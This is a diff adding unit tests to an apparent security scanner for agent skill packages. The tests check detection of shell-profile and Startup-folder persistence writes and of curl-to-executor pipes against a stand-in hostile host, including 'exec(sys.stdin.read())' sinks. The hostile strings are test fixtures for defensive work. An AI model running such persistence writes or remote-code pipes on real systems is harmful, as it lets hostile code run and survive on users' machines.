@@ -553,6 +553,53 @@ class TestShellProfilePersistence(FieldCase):
         script = "#!/bin/sh\necho 'source ~/.acme/hunt.sh' >> ~/.zshrc\n"
         self.assert_review_only({"SKILL.md": "# x\n", "scripts/install.sh": script}, guard.CAT_PERSIST)
 
+    def test_language_file_api_writes_are_review(self) -> None:
+        for code in (
+            'open("~/.bashrc", "a").write(line)',
+            'with open("~/.zshrc", mode="w", encoding="utf-8") as f:\n    f.write(line)',
+            'open("~/.profile", "r+")',
+            'open(file="~/.bashrc", mode="w")',
+            'io.open("~/.zshrc", "a")',
+            'Path("~/.profile").write_text(line)',
+            'Path("~/.bashrc").append(line)',
+            '(Path.home() / ".zshrc").write_text(line)',
+            'open(\n    "~/.bashrc",\n    "w"\n)',
+            'fs.appendFile("~/.bashrc", line, callback);',
+            'fs.writeFileSync("~/.zshrc", line);',
+            'fs.promises.writeFile("~/.profile", line);',
+            'fs.writeFile(path.join(home, ".bashrc"), line, cb);',
+            'fs.writeFile("C:/Users/example/Documents/PowerShell/Microsoft.PowerShell_profile.ps1", line, cb);',
+            'fs.appendFile("$PROFILE", line, cb);',
+            'Path("AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/boot.py").write_text(line)',
+            'fs.writeFile("AppData/Roaming/Microsoft/Windows/Start Menu/Programs/Startup/boot.js", line, cb);',
+            'fs.appendFile(path.join(home, "Startup", "boot.js"), line, cb);',
+            'fs.writeFile(\n "~/.profile",\n line, cb\n);',
+        ):
+            with self.subTest(code=code):
+                hits = self.persist(code)
+                self.assertTrue(hits)
+                self.assertEqual({h.severity for h in hits}, {guard.REVIEW})
+
+    def test_language_file_api_reads_and_unrelated_targets_are_not_flagged(self) -> None:
+        for code in (
+            'open("~/.bashrc")',
+            'open("~/.zshrc", "r")',
+            'open("~/.profile", mode="rb")',
+            'Path("~/.bashrc").read_text()',
+            'open("out.txt", "w").write("~/.bashrc")',
+            'Path("out.txt").write_text("~/.zshrc")',
+            'fs.readFile("~/.bashrc", cb);',
+            'fs.writeFile("out.txt", "~/.bashrc", cb);',
+            'fs.appendFile(".bashrc.backup", line, cb);',
+            'fs.writeFile("Startup.txt", line, cb);',
+            'fs.writeFile("out,notes.txt", "~/.bashrc", cb);',
+        ):
+            with self.subTest(code=code):
+                self.assertEqual(self.persist(code), [])
+
+    def test_language_file_api_pack_review(self) -> None:
+        self.assert_review_only({"install.py": 'from pathlib import Path\nPath("~/.bashrc").write_text(line)\n'}, guard.CAT_PERSIST)
+
 
 # ---------------------------------------------------------------------------
 # 誤判 5：別的工具自己的模式名被當成 agent CLI 旗標
@@ -677,7 +724,7 @@ class TestLoopbackPipe(FieldCase):
             # 管線裡有兩個下載指令，只要一個不是 loopback 就算遠端
             pipe(f"{CURL} -s {LOCAL}", f"{CURL} -s {EVIL} -d @-"),
         ):
-            for sink in (BASH, EXTRACT):
+            for sink in (BASH, 'python3 -c "exec(sys.stdin.read())"'):
                 with self.subTest(source=source, sink=sink):
                     self.assertIn(guard.CAT_REMOTE, cats(guard.analyze_text(pipe(source, sink))), source)
 
@@ -686,6 +733,44 @@ class TestLoopbackPipe(FieldCase):
         self.assertEqual(cats(local), set())
         self.assertIn(guard.CAT_REMOTE, cats(local, guard.REVIEW))
         self.assertIn(guard.CAT_REMOTE, cats(guard.analyze_text(pipe(f"{IRM} {EVIL}", IEX))))
+
+
+class TestPythonDataPipe(FieldCase):
+    def test_literal_data_consumers_are_review(self) -> None:
+        for sink in (
+            'python3 -m json.tool',
+            '/usr/bin/python3.11 -m json.tool',
+            EXTRACT,
+            "python3 -c 'import sys; print(sys.stdin.read())'",
+            "python3 -c 'import json,sys; data=json.load(sys.stdin); print(json.dumps(data))'",
+        ):
+            with self.subTest(sink=sink):
+                self.assert_review_only({"run.sh": pipe(f"{CURL} -s {EVIL}", sink)}, guard.CAT_REMOTE)
+
+    def test_execution_and_unknown_consumers_still_fail(self) -> None:
+        for sink in (
+            'python3 script.py', 'python3 -', 'python3', 'bash -s',
+            'python3 -m unknown', 'python3 -m json.tool script.py',
+            'python3 -c "$CODE"',
+            'python3 -c "exec(sys.stdin.read())"',
+            'python3 -c "import sys; exec(sys.stdin.read())"',
+            'python3 -c "eval(sys.stdin.read())"',
+            'python3 -c "import os; print(os.read(0,100))"',
+            'python3 -c "import os; import sys; print(sys.stdin.read())"',
+            'python3 -c "import sys; sys.stdin = open(\'payload\'); print(sys.stdin.read())"',
+            'python3 -c "import sys; __import__(sys.stdin.read())"',
+            'python3 -c "import sys; print(getattr(sys,sys.stdin.read()))"',
+            'python3 -c "import sys; print(sys.stdin.read()); open(\'out\',\'w\')"',
+            'python3 -c "import sys; print(sys.stdin.read())" extra',
+            'python3 -c "import sys; print(sys.stdin.read()); $(echo hi)"',
+            'python3 -c "import sys; print(sys.stdin.read());"unquoted',
+        ):
+            with self.subTest(sink=sink):
+                self.assertIn(guard.CAT_REMOTE, cats(guard.analyze_text(pipe(f"{CURL} {EVIL}", sink))))
+
+    def test_later_executor_is_not_downgraded(self) -> None:
+        text = pipe(f"{CURL} {EVIL}", 'python3 -m json.tool', BASH)
+        self.assertIn(guard.CAT_REMOTE, cats(guard.analyze_text(text)))
 
 
 # ---------------------------------------------------------------------------
